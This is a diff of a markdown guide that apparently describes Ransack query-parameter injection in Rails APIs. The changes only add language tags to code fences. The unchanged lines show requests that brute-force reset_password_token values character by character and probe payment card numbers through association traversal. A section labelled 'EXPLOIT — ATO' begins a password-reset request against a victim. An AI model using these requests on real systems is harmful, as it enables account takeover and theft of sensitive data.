@@ -32,7 +32,7 @@ Filtered results or valid empty set (not error) → Ransack active.
 
 ### 2. Enumerate searchable attributes
 
-```
+```http
 GET /api/v1/users?q[reset_password_token_start]=a HTTP/1.1
 # → SQL: WHERE users.reset_password_token LIKE 'a%'
 # Non-error response (even 0 results) = attribute searchable
@@ -40,7 +40,7 @@ GET /api/v1/users?q[reset_password_token_start]=a HTTP/1.1
 
 ### 3. Traverse associations
 
-```
+```http
 GET /api/v1/users?q[payment_profiles_card_number_start]=4111 HTTP/1.1
 # Pattern: association_name_column_name_predicate
 ```
@@ -76,7 +76,7 @@ print(f"Reset token: {token}")
 
 ## Example Requests
 
-```
+```text
 # Char matches:
 GET /api/v1/users?q[reset_password_token_start]=a3f HTTP/1.1
 # {"count": 1, "results": [{"id": 42, "name": "John Doe"}]}
@@ -96,7 +96,7 @@ active.
 
 **EXPLOIT — ATO:**
 
-```
+```http
 POST /api/v1/password/reset HTTP/1.1
 {"email": "victim@target.example.com"}
 
